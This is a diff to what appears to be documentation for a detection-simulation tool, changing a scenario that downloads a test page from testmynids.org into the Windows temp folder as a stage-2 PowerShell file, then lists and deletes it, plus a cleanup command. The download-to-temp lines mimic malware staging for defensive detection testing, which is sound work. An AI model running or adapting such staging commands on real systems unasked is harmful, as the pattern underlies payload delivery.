@@ -137,7 +137,7 @@ echo '[*] Not executed - just staged for BIOC detection'
 **windows**
 
 ```bash
-Invoke-WebRequest -UseBasicParsing -Uri http://testmynids.org/uid/index.html -OutFile $env:TEMP\cortexsim_stage2.ps1
+Invoke-WebRequest -UseBasicParsing -Uri http://testmynids.org/uid/index.html -OutFile $env:TEMP\cortexsim_stage2.ps1; Get-Item $env:TEMP\cortexsim_stage2.ps1 | Select-Object FullName, Length; Remove-Item -Force $env:TEMP\cortexsim_stage2.ps1
 ```
 
 </details>
@@ -163,7 +163,8 @@ Invoke-WebRequest -UseBasicParsing -Uri http://testmynids.org/uid/index.html -Ou
 
 ```bash
 rm -f /tmp/cortexsim_stage2.sh
-echo '[CortexSim] SIM-MP-001 cleanup complete - no persistent artifacts'
+cmd.exe /c if exist "%TEMP%\cortexsim_stage2.ps1" del /f /q "%TEMP%\cortexsim_stage2.ps1"
+echo '[CortexSim] SIM-MP-001 cleanup complete - staged stage-2 files removed'
 ```
 
 ---
